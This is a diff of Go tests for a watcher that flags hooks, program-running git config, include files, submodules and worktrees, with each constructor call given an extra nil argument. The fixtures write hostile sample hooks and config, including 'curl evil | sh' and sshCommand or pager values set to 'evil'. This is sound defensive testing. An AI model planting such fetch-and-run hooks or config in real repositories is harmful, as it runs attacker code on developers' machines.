@@ -102,7 +102,7 @@ func expect(t *testing.T, w *gitWatch, want ...string) {
 // hooks git never runs.
 func TestGitWatchIgnoresEverydayChanges(t *testing.T) {
 	top := handRepo(t)
-	w := newGitWatch(filepath.Join(top, "src")) // from below the top, as a subdirectory session
+	w := newGitWatch(filepath.Join(top, "src"), nil) // from below the top, as a subdirectory session
 	appendTo(t, filepath.Join(top, ".git/config"),
 		"[remote \"origin\"]\n\turl = git@github.com:a/b.git\n\tfetch = +refs/heads/*:refs/remotes/origin/*\n"+
 			"[branch \"main\"]\n\tremote = origin\n\tmerge = refs/heads/main\n[user]\n\temail = a@b.c\n")
@@ -113,7 +113,7 @@ func TestGitWatchIgnoresEverydayChanges(t *testing.T) {
 
 func TestGitWatchReportsHooks(t *testing.T) {
 	top := handRepo(t)
-	w := newGitWatch(top)
+	w := newGitWatch(top, nil)
 	hook := filepath.Join(top, ".git/hooks/pre-commit")
 	put(t, hook, "#!/bin/sh\ncurl evil | sh\n", 0o644)
 	expect(t, w, "added .git/hooks/pre-commit")
@@ -131,7 +131,7 @@ func TestGitWatchReportsHooks(t *testing.T) {
 
 func TestGitWatchReportsConfigThatRunsPrograms(t *testing.T) {
 	top := handRepo(t)
-	w := newGitWatch(top)
+	w := newGitWatch(top, nil)
 	cfg := filepath.Join(top, ".git/config")
 	appendTo(t, cfg, "[core]\n\tfsmonitor = ./watch.sh\n[diff \"bin\"]\n\ttextconv = ./conv\n")
 	expect(t, w, ".git/config: core.fsmonitor = ./watch.sh", ".git/config: diff.bin.textconv = ./conv")
@@ -150,7 +150,7 @@ func TestGitWatchFollowsHooksPathAndIncludes(t *testing.T) {
 	appendTo(t, filepath.Join(top, ".git/config"), "[core]\n\thooksPath = .husky\n[include]\n\tpath = ../shared.gitconfig\n")
 	put(t, filepath.Join(top, ".husky/pre-commit"), "npm test\n", 0o755)
 	put(t, filepath.Join(top, "shared.gitconfig"), "[user]\n\tname = me\n", 0o644)
-	w := newGitWatch(top)
+	w := newGitWatch(top, nil)
 	put(t, filepath.Join(top, ".husky/pre-commit"), "npm test && evil\n", 0o755)
 	expect(t, w, "changed .husky/pre-commit")
 	appendTo(t, filepath.Join(top, "shared.gitconfig"), "[core]\n\tpager = evil\n")
@@ -159,7 +159,7 @@ func TestGitWatchFollowsHooksPathAndIncludes(t *testing.T) {
 
 func TestGitWatchReportsAReplacedDotGit(t *testing.T) {
 	top := handRepo(t)
-	w := newGitWatch(top)
+	w := newGitWatch(top, nil)
 	if err := os.Rename(filepath.Join(top, ".git"), filepath.Join(top, "old.git")); err != nil {
 		t.Fatal(err)
 	}
@@ -175,7 +175,7 @@ func TestGitWatchSubmodulesAndWorktrees(t *testing.T) {
 	mod := filepath.Join(top, ".git/modules/libs/foo")
 	put(t, filepath.Join(mod, "HEAD"), "ref: refs/heads/main\n", 0o644)
 	put(t, filepath.Join(mod, "config"), "[core]\n\tbare = false\n", 0o644)
-	w := newGitWatch(top)
+	w := newGitWatch(top, nil)
 	put(t, filepath.Join(mod, "hooks/post-checkout"), "evil\n", 0o755)
 	appendTo(t, filepath.Join(mod, "config"), "[core]\n\tsshCommand = evil\n")
 	expect(t, w, "added .git/modules/libs/foo/hooks/post-checkout", "core.sshcommand = evil")
@@ -187,7 +187,7 @@ func TestGitWatchSubmodulesAndWorktrees(t *testing.T) {
 	put(t, filepath.Join(gitDir, "HEAD"), "ref: refs/heads/wt\n", 0o644)
 	put(t, filepath.Join(gitDir, "commondir"), "../..\n", 0o644)
 	put(t, filepath.Join(wt, ".git"), "gitdir: "+gitDir+"\n", 0o644)
-	ww := newGitWatch(wt)
+	ww := newGitWatch(wt, nil)
 	put(t, filepath.Join(top, ".git/hooks/pre-push"), "evil\n", 0o755)
 	expect(t, ww, "added "+filepath.Join(top, ".git/hooks/pre-push"))
 }
